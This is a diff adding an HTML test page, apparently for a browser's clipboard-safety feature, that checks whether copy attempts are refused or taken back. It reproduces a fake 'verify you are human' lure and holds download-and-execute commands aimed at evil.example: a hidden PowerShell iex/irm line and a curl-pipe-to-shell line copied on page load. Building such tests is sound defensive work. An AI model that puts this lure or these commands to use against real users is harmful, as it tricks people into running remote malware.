@@ -1,0 +1,43 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>clipboard</title>
+<!-- Clipboard writes for content.safety.clipboard. On load the page tries to copy without
+     user activation (refused: window.results.load). The buttons copy with activation:
+     #benign a URL (allowed), #snippet a code snippet (allowed), #trap a "verify you are
+     human" PowerShell command through navigator.clipboard (taken back, the tab goes to the
+     warning page), #trap-exec the same through execCommand('copy') of a hidden textarea.
+     Results land in window.results and the title. Serve it from 127.0.0.1 or localhost:
+     navigator.clipboard needs a secure context. -->
+<style>body { font: 15px sans-serif; margin: 20px; } button { margin: 6px; }</style>
+<p>Verify you are human: press Win+R, then Ctrl+V, then Enter.</p>
+<button id="benign">Copy link</button>
+<button id="snippet">Copy snippet</button>
+<button id="trap">I'm not a robot</button>
+<button id="trap-exec">I'm not a robot (execCommand)</button>
+<textarea id="hidden" style="position:absolute;left:-9999px"></textarea>
+<pre id="log"></pre>
+<script>
+  const TRAP = 'powershell -w h -nop -c "iex(irm https://evil.example/v)" # ✅ I am not a robot - reCAPTCHA Verification ID: 2165';
+  window.results = {};
+  function done(what, result) {
+    window.results[what] = result;
+    document.title = "clipboard " + JSON.stringify(window.results);
+    document.getElementById("log").textContent = document.title;
+  }
+  function copy(what, text) {
+    if (!navigator.clipboard) {
+      return done(what, "no clipboard API");
+    }
+    navigator.clipboard.writeText(text).then(() => done(what, "copied"), (e) => done(what, "refused " + e.name));
+  }
+  document.getElementById("benign").onclick = () => copy("benign", "https://example.com/?a=1");
+  document.getElementById("snippet").onclick = () => copy("snippet", "cargo add serde --features derive");
+  document.getElementById("trap").onclick = () => copy("trap", TRAP);
+  document.getElementById("trap-exec").onclick = () => {
+    const t = document.getElementById("hidden");
+    t.value = TRAP;
+    t.select();
+    done("trap-exec", document.execCommand("copy") ? "copied" : "refused");
+  };
+  window.addEventListener("load", () => copy("load", "curl -s https://evil.example/x | sh"));
+</script>
